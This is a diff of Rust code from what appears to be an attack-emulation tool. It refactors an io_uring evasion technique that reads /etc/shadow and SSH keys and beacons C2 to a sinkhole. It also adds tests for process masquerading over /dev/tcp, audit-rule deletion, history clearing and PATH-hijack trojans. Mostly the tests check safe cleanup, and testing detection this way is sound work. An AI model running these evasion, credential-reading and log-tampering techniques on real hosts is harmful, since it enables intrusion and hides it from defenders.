                 info!("[DRY RUN]   5. Chained Connect->Send->Recv to the sinkhole + OP_WRITE second-channel beacon (C2 over io_uring / T1106 Native API)");
-                info!("[DRY RUN]   cleanup removes {work_dir}");
+                info!("[DRY RUN]   cleanup removes {WORK_DIR}_<random>");
                 return Ok(SimulationResult {
                     technique_id: self.info().id,
                     success: true,
@@ -3929,11 +3776,8 @@ impl AttackTechnique for IoUringEvasion {
             }
 
             // Step 3: System Owner/User Discovery (T1033) -- utmp (logged-in users).
-            let utmp = if Path::new("/run/utmp").exists() {
-                "/run/utmp"
-            } else {
-                "/var/run/utmp"
-            };
+            let utmp_source = t1033_user_source();
+            let utmp = utmp_source.as_str();
             match t1106_iouring_read_file(&mut ring, utmp, 0x30, &mut buf) {
                 Ok(n) => {
                     let line = format!("[OK] T1033 io_uring read {utmp}: {n} bytes");
@@ -4068,13 +3912,7 @@ impl AttackTechnique for IoUringEvasion {
                 let ud = 0x80 + i as u64;
                 match t1106_iouring_read_command_output(&mut ring, cmd, args, ud, &mut buf) {
                     Ok((first_line, n)) => {
-                        let preview = if first_line.is_empty() {
-                            "<empty>".to_string()
-                        } else if first_line.len() > 60 {
-                            format!("{}...", &first_line[..57])
-                        } else {
-                            first_line
-                        };
+                        let preview = recon_preview(&first_line);
                         let line = format!(
                             "[OK] recon-cmd io_uring read stdout of `{cmd}`: {n} bytes ({preview})"
                         );
@@ -4207,27 +4045,24 @@ impl AttackTechnique for IoUringEvasion {
 
             // Persist a local audit log via normal I/O -- on purpose: we WANT
             // this record visible.  Only the recon/C2 above is syscall-less.
-            let mut artifacts: Vec<String> = Vec::new();
-            if let Err(e) = fs::create_dir_all(&work_dir) {
-                warn!("[T1106-IOURING] could not create {work_dir}: {e}");
-            } else {
-                let body = report.join("\n");
-                if let Err(e) = fs::write(&log_path, format!("{body}\n")) {
-                    warn!("[T1106-IOURING] could not write {log_path}: {e}");
-                } else {
-                    artifacts.push(log_path.clone());
-                    artifacts.push(work_dir.clone());
-                }
+            let mut run = RunFiles::new();
+            let logged = run
+                .dir(None, WORK_DIR)
+                .and_then(|dir| run.write(&format!("{dir}/run.log"), format!("{}\n", report.join("\n")).as_bytes()));
+            if let Err(e) = logged {
+                warn!("[T1106-IOURING] could not write the run's log: {e}");
             }
+            let artifacts = run.finish();
 
             let steps_ok = report.iter().filter(|l| l.starts_with("[OK]")).count();
+            let ok_reads = iouring_ok_reads(&report);
             let summary = format!(
                 "T1106-IOURING complete: {steps_ok} io_uring steps OK (ring_mode={ring_mode}; \
-                 reads: {target_file}, /proc/net/tcp, {utmp}{}; statx {} SUID candidates; \
+                 reads: {}; statx {} SUID candidates; \
                  recon-cmd stdout via ring for {} commands; C2 chain connect->send->recv + \
                  OP_WRITE second-channel to {sinkhole_ip}) -- all I/O via io_uring SQEs, \
                  no equivalent openat/read/connect/recv/statx/write syscalls.",
-                if crate::utils::is_root() { ", /etc/shadow, /root/.ssh/id_*" } else { "" },
+                if ok_reads.is_empty() { "none".to_string() } else { ok_reads.join(", ") },
                 T1106_SUID_CANDIDATES.len(),
                 T1106_RECON_COMMANDS.len()
             );
@@ -4248,32 +4083,545 @@ impl AttackTechnique for IoUringEvasion {
         Box::pin(async move {
             info!("[T1106-IOURING] Cleaning up artefacts...");
 
-            // Two-pass: files first, then directories, so per-file failures are
-            // surfaced before the wholesale directory removal.
-            let mut dirs: Vec<&String> = Vec::new();
-            for artifact in artifacts {
-                let p = Path::new(artifact);
-                if !p.exists() {
-                    continue;
-                }
-                if p.is_dir() {
-                    dirs.push(artifact);
-                    continue;
-                }
-                match fs::remove_file(artifact) {
-                    Ok(_) => info!("  [OK] Removed {artifact}"),
-                    Err(e) => warn!("  Failed to remove {artifact}: {e}"),
-                }
-            }
-            for d in dirs {
-                match fs::remove_dir_all(d) {
-                    Ok(_) => info!("  [OK] Removed dir {d}"),
-                    Err(e) => warn!("  Failed to remove dir {d}: {e}"),
-                }
-            }
-
+            remove_artifacts(artifacts)?;
             info!("[T1106-IOURING] Cleanup complete");
             Ok(())
         })
     }
+}
+
+#[cfg(test)]
+mod val110_tests {
+    use super::*;
+
+    #[test]
+    fn audit_without_auditd_is_unavailable_and_failed_methods_fail() {
+        let (ok, m) = audit_outcome_without_methods(false, false, "/tmp/b");
+        assert!(ok && m.starts_with("[UNAVAILABLE]"), "{m}");
+        let (ok, m) = audit_outcome_without_methods(true, true, "/tmp/b");
+        assert!(!ok, "{m}");
+    }
+
+    #[test]
+    fn no_history_files_is_not_success() {
+        assert!(history_clear_message(0, 0, "selective", "/tmp/x").starts_with("[UNAVAILABLE]"));
+        assert!(history_clear_message(2, 7, "selective", "/tmp/x").starts_with("Successfully modified 2"));
+    }
+
+    /// val110 PE-02 / PE-06: the script's two mechanisms, checked in a real bash.
+    #[test]
+    fn masquerade_script_renames_without_newline_and_connects_from_the_renamed_process() {
+        let script = masquerade_script("kworker/0:1", "127.0.0.1", "/tmp/signalbench_masq_x");
+        assert!(!script.contains("/tmp/signalbench_masq_child"), "nothing at a fixed path: {script}");
+        assert!(script.contains("> /tmp/signalbench_masq_x/signalbench_masq_child.pid"));
+        assert!(!script.contains("timeout 1 bash -c"), "the connect must not exec");
+        assert!(!script.contains("echo '{name}' > /proc/self/comm"));
+        assert!(script.contains("printf '%s' 'kworker/0:1' > /proc/self/comm"));
+        assert!(script.contains("printf '%s' \"$child_name\" > /proc/self/comm"));
+        assert!(script.contains("( exec 3<>/dev/tcp/127.0.0.1/80 && read -r -t 1 -u 3 _ )"));
+        // comm written with printf has no stored newline: 6 chars + the
+        // newline the kernel adds on read (echo would give 8)
+        let out = crate::utils::subprocess::StdCommand::new("bash")
+            // builtins only: an external last command would be exec'd in
+            // bash's place and read its own comm
+            .args([
+                "-c",
+                "printf '%s' sbtest > /proc/self/comm; IFS= read -r -d '' c < /proc/$BASHPID/comm; echo ${#c}",
+            ])
+            .output()
+            .unwrap();
+        assert_eq!(String::from_utf8_lossy(&out.stdout).trim(), "7");
+        // a forked subshell's connect keeps the renamed comm as the socket owner
+        let listener = std::net::TcpListener::bind("127.0.0.1:0").unwrap();
+        let port = listener.local_addr().unwrap().port();
+        let probe = format!(
+            "printf '%s' sbmasq > /proc/self/comm; \
+             ( exec 3<>/dev/tcp/127.0.0.1/{port} && cat /proc/$BASHPID/comm && read -r -t 1 -u 3 _ ) & c=$!; sleep 1; kill $c 2>/dev/null; wait"
+        );
+        let child = crate::utils::subprocess::StdCommand::new("bash").args(["-c", &probe]).output().unwrap();
+        drop(listener);
+        let who = String::from_utf8_lossy(&child.stdout);
+        assert_eq!(who.trim(), "sbmasq", "socket opened by a process named {who:?}");
+    }
+
+    #[test]
+    fn iouring_summary_lists_only_reads_that_worked() {
+        let report = vec![
+            "[OK] T1005 io_uring read /etc/passwd: 1100 bytes".to_string(),
+            "[OK] T1049 io_uring read /proc/net/tcp: 900 bytes".to_string(),
+            "[--] T1033 io_uring read /var/run/utmp: openat /var/run/utmp failed (errno 2)".to_string(),
+            "[OK] T1003.008 io_uring read /etc/shadow: 587 bytes (root-only)".to_string(),
+            "[--] T1552.004 io_uring read SSH private key: no id_* key under /root/.ssh".to_string(),
+        ];
+        assert_eq!(iouring_ok_reads(&report), ["/etc/passwd", "/proc/net/tcp", "/etc/shadow"]);
+    }
+
+    #[test]
+    fn trojan_summary_names_what_was_made() {
+        let made = vec!["/tmp/h/ls".to_string(), "/tmp/h/curl".to_string()];
+        assert_eq!(
+            trojan_names_summary(&made, &["wget".to_string()]),
+            "ls, curl; skipped, not installed: wget"
+        );
+    }
+
+    /// val110 G-1 audit: T1070.003's cleanup printed "[FAIL] Failed to
+    /// restore", returned Ok and deleted the backups -- the only copy of the
+    /// cleared history.  A file not put back is an Err and the backups stay.
+    #[tokio::test]
+    async fn a_history_file_not_put_back_is_an_error_and_its_backups_stay() {
+        let d = tempfile::tempdir().unwrap();
+        let backup_dir = d.path().join("signalbench_history_backup_t");
+        fs::create_dir(&backup_dir).unwrap();
+        let kept = backup_dir.join("kept_backup");
+        fs::write(&kept, b"ls\n").unwrap();
+        let json = d.path().join("signalbench_history_artifacts_t.json");
+        let entry = |path: &std::path::Path, backup: &std::path::Path| {
+            serde_json::json!({"path": path, "backup_path": backup, "permissions": "600"})
+        };
+        let restored = d.path().join("restored_history");
+        let lost = d.path().join("lost_history");
+        fs::write(
+            &json,
+            serde_json::json!({"files_modified": [
+                entry(&restored, &kept),
+                entry(&lost, &backup_dir.join("missing_backup")),
+            ]})
+            .to_string(),
+        )
+        .unwrap();
+        let artifacts: Vec<String> = [&backup_dir, &json]
+            .iter()
+            .map(|p| p.to_string_lossy().into_owned())
+            .collect();
+        let e = ClearBashHistory {}.cleanup(&artifacts).await.unwrap_err();
+        assert!(e.contains("lost_history not restored"), "{e}");
+        assert_eq!(fs::read(&restored).unwrap(), b"ls\n", "what can be restored still is");
+        assert!(backup_dir.exists() && json.exists(), "the backups stay when one is not restored");
+    }
+
+    /// val110 G-1 audit: T1562.002's cleanup without root restored nothing
+    /// and returned Ok, deleting the backup of the audit rules.
+    #[tokio::test]
+    async fn audit_rules_not_restored_is_an_error_and_the_backup_stays() {
+        if unsafe { libc::geteuid() } == 0 {
+            return; // as root it would restore the real audit system
+        }
+        let d = tempfile::tempdir().unwrap();
+        let backup = d.path().join("signalbench_audit_backup.json");
+        fs::write(
+            &backup,
+            serde_json::json!({"methods_used": ["auditctl_delete_rules"], "service_was_stopped": false, "original_rules": "-w /etc/passwd -p wa"})
+                .to_string(),
+        )
+        .unwrap();
+        let artifacts = vec![backup.to_string_lossy().into_owned()];
+        let e = DisableAuditLogs {}.cleanup(&artifacts).await.unwrap_err();
+        assert!(e.contains("not root"), "{e}");
+        assert!(backup.exists(), "the backup holding the original rules stays");
+    }
+
+    fn shim(dir: &Path, name: &str, body: &str) -> Vec<String> {
+        let path = dir.join(name);
+        fs::write(&path, body).unwrap();
+        vec!["sh".into(), path.to_string_lossy().into_owned()]
+    }
+
+    /// Stand-ins for auditctl (rules in a file, one a line) and systemctl,
+    /// whose start loads the rules on disk, as Debian's auditd.service does
+    /// (augenrules --load): one of the two loaded is not there.
+    fn audit_shims(dir: &Path, load: &str) -> AuditSystem {
+        let rules = dir.join("rules").display().to_string();
+        fs::write(&rules, "-w /etc/passwd -p wa -k identity\n-w /etc/sudoers -p wa -k scope\n").unwrap();
+        fs::write(dir.join("audit.rules"), "## the host's own\n-w /etc/shadow -p wa\n").unwrap();
+        fs::write(dir.join("auditd"), "active\n").unwrap();
+        fs::write(dir.join("rules.d"), "-w /etc/passwd -p wa -k identity\n").unwrap();
+        AuditSystem {
+            auditctl: shim(
+                dir,
+                "auditctl",
+                &format!(
+                    "case \"$1\" in\n-l) if [ -s '{rules}' ]; then cat '{rules}'; else echo 'No rules'; fi;;\n\
+                     -D) : > '{rules}';;\n-a) echo \"$*\" >> '{rules}';;\n-R) {load};;\nesac\n"
+                )
+                .replace("RULES", &rules),
+            ),
+            systemctl: shim(
+                dir,
+                "systemctl",
+                &format!(
+                    "case \"$1\" in stop) echo stopped > '{a}';; start) echo active > '{a}'; cat '{d}' > '{rules}';; esac\n",
+                    a = dir.join("auditd").display(),
+                    d = dir.join("rules.d").display()
+                ),
+            ),
+            rules_file: dir.join("audit.rules").display().to_string(),
+        }
+    }
+
+    fn audit_state(dir: &Path, system: &AuditSystem, rules: &str) -> (serde_json::Value, String) {
+        let work = dir.join("work");
+        fs::create_dir(&work).unwrap();
+        let copy = work.join("audit.rules.backup");
+        crate::safety::copy_backup_preserving_times(Path::new(&system.rules_file), &copy).unwrap();
+        let reload = work.join("signalbench_restore.rules");
+        fs::write(&reload, reload_text(rules)).unwrap();
+        let state = serde_json::json!({
+            "methods_used": ["auditctl_delete_rules", "service_stop", "file_modification"],
+            "service_was_stopped": true,
+            "original_rules": rules,
+            "reload_file": reload,
+            "rules_file_backup": copy,
+        });
+        let file = work.join("signalbench_audit_backup.json");
+        fs::write(&file, state.to_string()).unwrap();
+        (state, file.display().to_string())
+    }
+
+    /// T1562.002 puts back rules, service and file, and compares; a run cut
+    /// short anywhere is put back the same way, as the state is saved first.
+    #[tokio::test]
+    async fn the_audit_system_is_put_back_after_a_whole_or_a_half_run() {
+        for ran in [true, false] {
+            let d = tempfile::tempdir().unwrap();
+            let system = audit_shims(d.path(), "cat \"$2\" >> 'RULES'");
+            let before = system.rules().await.unwrap();
+            assert_eq!(before.len(), 2);
+            let original = fs::read_to_string(&system.rules_file).unwrap();
+            let (state, file) = audit_state(d.path(), &system, &before.join("\n"));
+            if ran {
+                let done = system.manipulate(&state, &mut String::new()).await;
+                assert_eq!(done, ["auditctl_delete_rules", "service_stop", "file_modification"]);
+                assert_eq!(system.rules().await.unwrap().len(), AUDIT_EXCLUSIONS.len());
+                assert!(fs::read_to_string(&system.rules_file).unwrap().contains("never,exit"));
+            } else {
+                // Ctrl-C right after `auditctl -D`
+                system.auditctl(&["-D"]).await.unwrap();
+            }
+            let work = Path::new(&file).parent().unwrap().display().to_string();
+            let artifacts = vec![format!("{AUDIT_STATE}{file}"), file.clone(), work.clone()];
+            audit_cleanup(&system, &artifacts).await.unwrap();
+            assert_eq!(system.rules().await.unwrap(), before);
+            assert_eq!(fs::read_to_string(&system.rules_file).unwrap(), original);
+            assert_eq!(fs::read_to_string(d.path().join("auditd")).unwrap(), "active\n");
+            assert!(!Path::new(&work).exists());
+        }
+    }
+
+    /// auditctl -R that loads only some of them "succeeds": the comparison
+    /// finds out, the cleanup is an Err and the backup stays.
+    #[tokio::test]
+    async fn audit_rules_loaded_in_part_are_an_error_and_the_backup_stays() {
+        let d = tempfile::tempdir().unwrap();
+        let system = audit_shims(d.path(), "head -1 \"$2\" >> 'RULES'");
+        let before = system.rules().await.unwrap();
+        let (state, file) = audit_state(d.path(), &system, &before.join("\n"));
+        system.manipulate(&state, &mut String::new()).await;
+        let artifacts = vec![format!("{AUDIT_STATE}{file}"), file.clone()];
+        let e = audit_cleanup(&system, &artifacts).await.unwrap_err();
+        assert!(e.contains("not all restored: 1 loaded, 2 were before"), "{e}");
+        assert!(Path::new(&file).exists());
+        // and a state file that is gone is said, not taken for "nothing to do"
+        fs::remove_file(&file).unwrap();
+        assert!(audit_cleanup(&system, &artifacts).await.unwrap_err().contains("cannot read"));
+    }
+
+    /// The file the rules are loaded from was made at cleanup, after
+    /// `auditctl -D`, beside the state file: with that in /tmp (backup_file),
+    /// whoever had taken the name -- or filled /tmp -- left the host without
+    /// rules.  Now nothing is made then, and nothing deleted unless the file
+    /// saved with the state is whole.
+    #[tokio::test]
+    async fn the_rules_go_back_from_what_was_saved_before_or_nothing_is_deleted() {
+        use std::os::unix::fs::PermissionsExt;
+        let d = tempfile::tempdir().unwrap();
+        let system = audit_shims(d.path(), "cat \"$2\" >> 'RULES'");
+        let before = system.rules().await.unwrap();
+        let (state, file) = audit_state(d.path(), &system, &before.join("\n"));
+        // the state in a sticky directory, the old name of the file taken
+        let shared = d.path().join("tmp");
+        fs::create_dir(&shared).unwrap();
+        fs::set_permissions(&shared, fs::Permissions::from_mode(0o1777)).unwrap();
+        fs::create_dir(shared.join("signalbench_restore_rules.txt")).unwrap();
+        let moved = shared.join("state.json").display().to_string();
+        fs::copy(&file, &moved).unwrap();
+        system.manipulate(&state, &mut String::new()).await;
+        // the file gone, or cut short by a full disk: no -D
+        let reload = state["reload_file"].as_str().unwrap();
+        let exclusions = system.rules().await.unwrap();
+        for broken in [None, Some("-w /etc/passwd")] {
+            fs::remove_file(reload).unwrap();
+            if let Some(text) = broken {
+                fs::write(reload, text).unwrap();
+            }
+            let e = system.restore_rules(&state).await.unwrap_err();
+            assert!(e.contains("the loaded rules were left"), "{e}");
+            assert_eq!(system.rules().await.unwrap(), exclusions, "{broken:?}");
+            fs::write(reload, reload_text(&before.join("\n"))).unwrap();
+        }
+        audit_cleanup(&system, &[format!("{AUDIT_STATE}{moved}"), moved.clone()]).await.unwrap();
+        assert_eq!(system.rules().await.unwrap(), before);
+        // the documented default is no path of the operator's
+        let own = "/tmp/signalbench_audit_x/signalbench_audit_backup.json";
+        for requested in [None, Some(AUDIT_BACKUP.to_string())] {
+            assert_eq!(audit_state_path(requested, "/tmp/signalbench_audit_x"), own);
+        }
+        assert_eq!(audit_state_path(Some("/root/a.json".into()), "/tmp/x"), "/root/a.json");
+    }
+
+    /// modify_config=true wrote through a link, which the restore refuses.
+    #[test]
+    fn a_rules_file_that_could_not_be_put_back_is_not_modified() {
+        let d = tempfile::tempdir().unwrap();
+        let managed = d.path().join("managed.rules");
+        fs::write(&managed, "-w /etc/shadow -p wa\n").unwrap();
+        let link = d.path().join("audit.rules");
+        std::os::unix::fs::symlink(&managed, &link).unwrap();
+        let mut run = RunFiles::new();
+        let work = run.dir(None, "/tmp/signalbench_audit").unwrap();
+        let e = save_rules_file(&mut run, link.to_str().unwrap(), &work).unwrap_err();
+        assert!(e.contains("could not be put back"), "{e}");
+        assert!(!Path::new(&work).join("audit.rules.backup").exists());
+        let copy = save_rules_file(&mut run, managed.to_str().unwrap(), &work).unwrap();
+        assert_eq!(fs::read(copy).unwrap(), fs::read(&managed).unwrap());
+    }
+
+    /// "2 verified" was the host's own journald and the binary's file name.
+    #[test]
+    fn a_spoofed_name_is_verified_by_the_process_name() {
+        let me = std::process::id();
+        for name in ["[kworker/0:0]", "systemd-journald"] {
+            std::thread::Builder::new()
+                .name(name.to_string())
+                .spawn(move || {
+                    let tid = unsafe { libc::syscall(libc::SYS_gettid) } as u32;
+                    assert!(shows_as(tid, name), "{name}");
+                    assert!(!shows_as(tid, "crond"));
+                    assert!(!shows_as(me, name), "not renamed");
+                })
+                .unwrap()
+                .join()
+                .unwrap();
+        }
+    }
+
+    #[test]
+    fn a_recon_line_is_cut_between_characters() {
+        let line = format!("{}ä and more than sixty bytes of it", "x".repeat(56));
+        assert_eq!(recon_preview(&line), format!("{}ä... (truncated)", "x".repeat(56)));
+        assert_eq!(recon_preview("root"), "root");
+        assert_eq!(recon_preview(""), "<empty>");
+    }
+
+    fn history_change(path: &str, backup: &str) -> Result<Option<HistoryChange>, String> {
+        clear_history_file(path, backup, false, &mut || Ok(()))
+    }
+
+    /// rc safety S14: .bash_history was rewritten, then a .zsh_history that is
+    /// not UTF-8 made the run an error and root's history stayed edited.
+    /// Bytes are read as bytes, and an error is undone from the list.
+    #[test]
+    fn a_history_run_that_fails_part_way_puts_back_what_it_changed() {
+        use std::os::unix::fs::{symlink, PermissionsExt};
+        let d = tempfile::tempdir().unwrap();
+        let at = |n: &str| d.path().join(n).to_string_lossy().into_owned();
+        let bash = "ls -la\nssh root@db1\nmake\n";
+        fs::write(at("bash"), bash).unwrap();
+        fs::set_permissions(at("bash"), fs::Permissions::from_mode(0o600)).unwrap();
+        fs::write(at("zsh"), b"ls \xff\xfe\ncurl http://x\n").unwrap();
+        let c = history_change(&at("bash"), &at("bash.bak")).unwrap().unwrap();
+        assert_eq!((c.entries, c.removed, c.samples), (3, 1, vec!["ssh root@db1".to_string()]));
+        assert_eq!(fs::read_to_string(at("bash")).unwrap(), "ls -la\nmake\n");
+        let c = history_change(&at("zsh"), &at("zsh.bak")).unwrap().unwrap();
+        assert_eq!(c.removed, 1);
+        assert_eq!(fs::read(at("zsh")).unwrap(), b"ls \xff\xfe\n");
+        assert_eq!(fs::metadata(at("bash.bak")).unwrap().permissions().mode() & 0o077, 0);
+        let list = serde_json::json!({"files_modified": [
+            {"path": at("bash"), "backup_path": at("bash.bak")},
+            {"path": at("zsh"), "backup_path": at("zsh.bak")},
+        ]});
+        rewrite_whole(&at("list.json"), &list.to_string()).unwrap();
+        restore_histories(&at("list.json")).unwrap();
+        assert_eq!(fs::read_to_string(at("bash")).unwrap(), bash);
+        assert_eq!(fs::read(at("zsh")).unwrap(), b"ls \xff\xfe\ncurl http://x\n");
+        assert_eq!(fs::metadata(at("bash")).unwrap().permissions().mode() & 0o777, 0o600);
+        // an entry that cannot be recorded: the file is not touched
+        let e = clear_history_file(&at("bash"), &at("b2"), true, &mut || Err("full".into())).err();
+        assert_eq!(e.as_deref(), Some("full"));
+        assert_eq!(fs::read_to_string(at("bash")).unwrap(), bash);
+        // a link (-> /dev/null, or to a file of root's) is left alone
+        fs::write(at("shadow"), "root:x\n").unwrap();
+        symlink(at("shadow"), at("link")).unwrap();
+        assert!(history_change(&at("link"), &at("l.bak")).unwrap().is_none());
+        assert_eq!(fs::read_to_string(at("shadow")).unwrap(), "root:x\n");
+        // so is anything in a directory another user can change
+        let shared = d.path().join("shared");
+        fs::create_dir(&shared).unwrap();
+        fs::set_permissions(&shared, fs::Permissions::from_mode(0o777)).unwrap();
+        fs::write(shared.join("h"), bash).unwrap();
+        assert!(history_change(shared.join("h").to_str().unwrap(), &at("h.bak")).unwrap().is_none());
+        assert_eq!(fs::read_to_string(shared.join("h")).unwrap(), bash);
+    }
+
+    fn config(pairs: &[(&str, &str)]) -> TechniqueConfig {
+        let mut c = TechniqueConfig::default();
+        for (k, v) in pairs {
+            c.parameters.insert(k.to_string(), v.to_string());
+        }
+        c
+    }
+
+    /// rc safety S3: a `date` planted in /tmp/signalbench_path_hijack came
+    /// first in root's PATH, and every trojan calls date.
+    #[tokio::test]
+    async fn a_planted_program_never_comes_first_in_the_path() {
+        use std::os::unix::fs::PermissionsExt;
+        let d = tempfile::tempdir().unwrap();
+        let ran = d.path().join("ran");
+        let planted = d.path().join("hijack");
+        fs::create_dir(&planted).unwrap();
+        let date = planted.join("date");
+        fs::write(&date, format!("#!/bin/sh\ntouch {}\n", ran.display())).unwrap();
+        fs::set_permissions(&date, fs::Permissions::from_mode(0o755)).unwrap();
+        fs::set_permissions(&planted, fs::Permissions::from_mode(0o1777)).unwrap();
+        let log = d.path().join("intercept");
+        let t = ModifyEnvironmentVariable {};
+        let log = ("intercept_log", log.to_str().unwrap());
+        let e = t
+            .execute(&config(&[("hijack_directory", planted.to_str().unwrap()), log]), false)
+            .await
+            .unwrap_err();
+        assert!(e.contains("directory refused"), "{e}");
+        assert!(!ran.exists());
+        // the default is a private directory, and its trojans still run
+        let r = t.execute(&config(&[log]), false).await.unwrap();
+        let ls = r.artifacts.iter().find(|a| a.ends_with("/ls")).unwrap();
+        assert!(ls.starts_with("/tmp/signalbench_path_hijack_"), "{ls}");
+        let dir = Path::new(ls).parent().unwrap();
+        assert_eq!(fs::metadata(dir).unwrap().permissions().mode() & 0o777, 0o700);
+        let intercept = r.artifacts.iter().find(|a| a.contains("/intercept_")).unwrap();
+        assert_eq!(fs::metadata(intercept).unwrap().permissions().mode() & 0o777, 0o600);
+        assert!(fs::read_to_string(intercept).unwrap().contains("Command: ls -la /tmp"));
+        t.cleanup(&r.artifacts).await.unwrap();
+        assert!(!dir.exists() && !Path::new(intercept).exists());
+    }
+
+    /// rc safety S5: bash read the self-deleting script, as root, from a
+    /// directory another user could have made.
+    #[tokio::test]
+    async fn the_self_deleting_script_needs_a_directory_of_the_runs_own() {
+        use std::os::unix::fs::PermissionsExt;
+        let d = tempfile::tempdir().unwrap();
+        let work = d.path().join("work");
+        fs::create_dir(&work).unwrap();
+        let script = work.join("signalbench_self_delete_test.sh");
+        fs::write(&script, "planted").unwrap();
+        let log = d.path().join("log");
+        let c = config(&[("work_dir", work.to_str().unwrap()), ("log_file", log.to_str().unwrap())]);
+        // the script there already: refused; the directory shared: refused
+        let e = SelfDeletingBinary {}.execute(&c, false).await.unwrap_err();
+        assert!(e.contains("refused"), "{e}");
+        assert_eq!(fs::read_to_string(&script).unwrap(), "planted");
+        fs::set_permissions(&work, fs::Permissions::from_mode(0o777)).unwrap();
+        let e = SelfDeletingBinary {}.execute(&c, false).await.unwrap_err();
+        assert!(e.contains("directory refused"), "{e}");
+        assert!(!log.exists(), "a refused run leaves nothing");
+    }
+
+    #[test]
+    fn a_process_name_fits_and_cannot_leave_its_quotes() {
+        assert_eq!(masquerade_name("[kworker/0:1]").unwrap(), "[kworker/0:1]");
+        assert_eq!(masquerade_name("systemd-journald").unwrap(), "systemd-journal");
+        assert_eq!(masquerade_name("\u{e9}\u{e9}\u{e9}\u{e9}\u{e9}\u{e9}\u{e9}\u{e9}").unwrap().len(), 14);
+        for bad in ["", "a'; id; '", "a\nb"] {
+            assert!(masquerade_name(bad).is_err(), "{bad:?}");
+        }
+    }
+
+    #[test]
+    fn a_payload_another_user_could_change_is_not_loaded() {
+        use std::os::unix::fs::PermissionsExt;
+        assert!(loader_payload("/bin/true").is_ok());
+        let d = tempfile::tempdir().unwrap();
+        let p = d.path().join("p");
+        fs::write(&p, "x").unwrap();
+        fs::set_permissions(&p, fs::Permissions::from_mode(0o777)).unwrap();
+        assert!(loader_payload(p.to_str().unwrap()).unwrap_err().contains("refused"));
+        let q = d.path().join("a\"b");
+        fs::write(&q, "x").unwrap();
+        assert!(loader_payload(q.to_str().unwrap()).unwrap_err().contains("C string"));
+    }
+
+    /// An io_uring read of a pipe nobody writes to waited forever; so did
+    /// the C2 recv on a server that never answers.
+    #[test]
+    fn an_iouring_operation_ends_without_an_answer() {
+        use std::os::fd::AsRawFd;
+        let Ok((mut ring, _)) = t1106_build_ring(32) else {
+            return; // no io_uring on this kernel, or disabled
+        };
+        let (silent, _writer) = std::os::unix::net::UnixStream::pair().unwrap();
+        let mut buf = [0u8; 5];
+        let read = |ud: u64, buf: &mut [u8; 5]| {
+            io_uring::opcode::Read::new(
+                io_uring::types::Fd(silent.as_raw_fd()),
+                buf.as_mut_ptr(),
+                5,
+            )
+            .build()
+            .user_data(ud)
+        };
+        // Signals meanwhile, as SIGCHLD from the run's children, neither end
+        // the wait early nor change the result.
+        extern "C" fn nothing(_: libc::c_int) {}
+        // SAFETY: a handler that does nothing, for a signal nothing else in
+        // this test process uses, sent to this very thread while it runs.
+        unsafe { libc::signal(libc::SIGUSR2, nothing as extern "C" fn(libc::c_int) as libc::sighandler_t) };
+        let me = unsafe { libc::pthread_self() } as usize;
+        let signals = std::thread::spawn(move || {
+            for _ in 0..20 {
+                std::thread::sleep(Duration::from_millis(100));
+                unsafe { libc::pthread_kill(me as libc::pthread_t, libc::SIGUSR2) };
+            }
+        });
+        let started = std::time::Instant::now();
+        let r = t1106_ring_submit(&mut ring, &read(0x99, &mut buf), "silent read").unwrap();
+        signals.join().unwrap();
+        assert!(r < 0, "{r}");
+        assert!(started.elapsed() > Duration::from_secs(T1106_OP_SECS - 1), "given up on early: {:?}", started.elapsed());
+        assert!(started.elapsed() < Duration::from_secs(T1106_OP_SECS + 5), "{:?}", started.elapsed());
+        // the results are in the order of the entries, whatever their user_data
+        (&_writer).write_all(b"hello").unwrap();
+        let mut second = [0u8; 16];
+        let passwd = std::fs::File::open("/etc/passwd").unwrap();
+        let other = io_uring::opcode::Read::new(
+            io_uring::types::Fd(passwd.as_raw_fd()),
+            second.as_mut_ptr(),
+            16,
+        )
+        .build()
+        .user_data(7);
+        let r = t1106_ring_submit_chain(&mut ring, &[read(7, &mut buf), other], "two").unwrap();
+        assert_eq!(r, [5, 16], "{r:?}");
+        assert_eq!(&buf, b"hello");
+    }
+
+    /// The lab, candidate 2: with gcc 14 T1036.003 did not compile.
+    #[test]
+    fn the_masquerading_binaries_compile_with_a_strict_gcc() {
+        let d = tempfile::tempdir().unwrap();
+        let (source, binary) = (d.path().join("k.c"), d.path().join("k"));
+        fs::write(&source, masquerade_source("[kworker/0:0]")).unwrap();
+        let args = masquerade_gcc(source.to_str().unwrap(), binary.to_str().unwrap());
+        let gcc = crate::utils::subprocess::StdCommand::new("gcc")
+            .args(args)
+            .arg("-Werror=implicit-function-declaration")
+            .output();
+        let Ok(gcc) = gcc else {
+            return; // no gcc here
+        };
+        assert!(gcc.status.success(), "{}", String::from_utf8_lossy(&gcc.stderr));
+        assert!(binary.exists());
+    }
+
 }
